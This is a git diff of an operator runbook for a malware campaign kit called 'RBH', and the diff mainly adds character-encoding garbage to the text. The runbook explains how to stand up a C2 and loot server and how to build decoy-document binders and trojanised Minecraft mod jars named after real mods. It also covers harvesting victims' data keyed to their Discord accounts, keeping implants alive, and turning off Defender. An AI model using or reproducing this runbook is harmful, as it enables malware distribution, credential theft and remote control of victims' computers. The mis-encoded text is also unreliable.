@@ -1,4 +1,4 @@
-# RBH — Operator Runbook
+﻿# RBH â€” Operator Runbook
 
 Everything you actually do. The kit handles the rest.
 
@@ -9,7 +9,7 @@ Everything you actually do. The kit handles the rest.
 ```bash
 # transfer rbh-vps-kit.zip to the box, then:
 python3 -m zipfile -e rbh-vps-kit.zip /opt/rbh-kit    # or: unzip rbh-vps-kit.zip -d /opt/rbh-kit
-cd /opt/rbh-kit && sudo bash setup.sh                  # NOT ./setup.sh — zips carry no exec bit
+cd /opt/rbh-kit && sudo bash setup.sh                  # NOT ./setup.sh â€” zips carry no exec bit
 ```
 
 Wait for `[+] setup complete`. That's the whole install: packages, toolchain,
@@ -21,11 +21,11 @@ timer. Nothing else to run.
 | # | action |
 |---|---|
 | 1 | Open **10013** (pull + panel + loot), **8888** (C2), **31337** (operator client) on the box's firewall |
-| 2 | GitHub `vps.txt` → `base=http://<ip>:10013` and `key=` **matching the campaign key** |
-| 3 | GitHub `c2.txt` → `<ip>:8888` |
-| 4 | Panel → Settings → set **Key** to the same campaign key (and Base URL to the box's) |
-| 5 | Panel → Rotate now (or `sudo /opt/rbh-builder/tools/rotate.sh`) so artifacts bake the values |
-| 6 | Done — everything resolves from GitHub at runtime |
+| 2 | GitHub `vps.txt` â†’ `base=http://<ip>:10013` and `key=` **matching the campaign key** |
+| 3 | GitHub `c2.txt` â†’ `<ip>:8888` |
+| 4 | Panel â†’ Settings â†’ set **Key** to the same campaign key (and Base URL to the box's) |
+| 5 | Panel â†’ Rotate now (or `sudo /opt/rbh-builder/tools/rotate.sh`) so artifacts bake the values |
+| 6 | Done â€” everything resolves from GitHub at runtime |
 
 ## 3. Daily operator work (panel via SSH tunnel)
 
@@ -42,13 +42,13 @@ upload stay public on `<ip>:10013` for implants.)
 The line is `stage1-run.exe --rbh-run=<token>`. Token rotates daily at
 03:17 UTC; yesterday's line is dead.
 
-**Binder delivery** - Binders tab → upload the decoy file → Build. The type
+**Binder delivery** - Binders tab â†’ upload the decoy file â†’ Build. The type
 (pdf/docx/xlsx/pptx/png/scr/jar) and display name are detected from the file
 itself (an "advanced" section overrides). Double-clicks are guarded: a build
 already running refuses a second one. Victim double-clicks; the chain does
 the rest.
 
-**Mod-jar delivery** — Binders tab → type `jar` → name it like a mod
+**Mod-jar delivery** â€” Binders tab â†’ type `jar` â†’ name it like a mod
 (`Sodium-0.5.8.jar`). This is a real Fabric mod jar: the victim drops it in
 `mods/`, the loader calls our entrypoint (a `ModInitializer` named after the
 mod, bridge payload encrypted inside) and the chain runs. Upload a real mod
@@ -59,25 +59,23 @@ installs it).
 **Loot** - Loot tab lists every machine by Discord account name (falls back
 to hostname, then serial). Download decrypts the blob per request; nothing
 sensitive sits in plaintext on the server. Blobs older than 7 days prune
-automatically. With `FIREBASE_PROJECT` + `FIREBASE_SA` set in
-`campaign.conf`, blobs are offloaded to Firestore and deleted from the VPS
-disk right after upload.
+automatically. With `FIREBASE_BUCKET` (Storage) or `FIREBASE_PROJECT` (Firestore) + the service-account JSON set in `campaign.conf`, blobs are offloaded and deleted from the VPS disk right after upload.
 
-**Sessions** — sliver client on your PC points at the operator cfg
-(panel → opcfg), connects to `<ip>:31337`.
+**Sessions** â€” sliver client on your PC points at the operator cfg
+(panel â†’ opcfg), connects to `<ip>:31337`.
 
 ## 4. Campaign rotation (key or host change)
 
 1. Edit GitHub `vps.txt` (`base=` / `key=`) and/or `c2.txt`.
-2. Panel → Settings → set the matching Key/Base URL.
-3. Rotate once — baked fallbacks, nginx gate and artifacts all move together.
+2. Panel â†’ Settings â†’ set the matching Key/Base URL.
+3. Rotate once â€” baked fallbacks, nginx gate and artifacts all move together.
 
 The pull key must **always agree** between GitHub `vps.txt` and the panel's
 campaign key, or pulls 403.
 
 ## 5. After testing on your own machine (wipe)
 
-Run as admin — removes every artifact and restores Defender:
+Run as admin â€” removes every artifact and restores Defender:
 
 ```powershell
 Stop-Process -Name RuntimeBrokerHost,Active -Force -EA SilentlyContinue
@@ -94,14 +92,14 @@ Remove-Item "$env:TEMP\rbhloot" -Recurse -Force -EA SilentlyContinue
 ```
 
 Then **reboot**. Tamper Protection blocks re-enabling real-time protection
-from a session — a restart restores it automatically. Verify:
-`Get-MpComputerStatus | Select RealTimeProtectionEnabled` → True.
+from a session â€” a restart restores it automatically. Verify:
+`Get-MpComputerStatus | Select RealTimeProtectionEnabled` â†’ True.
 
 ## 6. When something breaks
 
 | symptom | cause | fix |
 |---|---|---|
-| pulls 403 | GitHub key ≠ panel key | sync them, rotate once |
+| pulls 403 | GitHub key â‰  panel key | sync them, rotate once |
 | no session, pulls 200 | beacon can't reach C2 | `c2.txt` points at the right `<ip>:8888` |
 | chain dies after stage 1 pull | server serving a stale build | re-sync: `cp /opt/rbh-builder/out/* /srv/payload/<build>/` or rotate |
 | loot page empty | panel just restarted mid-name-cache | refresh; names cache once per blob |
@@ -113,10 +111,10 @@ from a session — a restart restores it automatically. Verify:
 - Daily 03:17 UTC: rebuild, new build id + token, publish, gate re-render,
   48 h build prune, 7 d loot prune. `flock`-guarded, panel-safe.
 - Guardian: heartbeat watch (60 s), relaunches the payload, single global
-  mutex — one instance per machine ever.
+  mutex â€” one instance per machine ever.
 - Old implants re-register automatically after any VPS rebuild.
 
 ---
 
-Kit zip: `rbh-vps-kit.zip` (222 MB) — one file, any box, back online in one
+Kit zip: `rbh-vps-kit.zip` (222 MB) â€” one file, any box, back online in one
 command. Source: GitHub `procatt182/s-source`. Nothing else to remember.
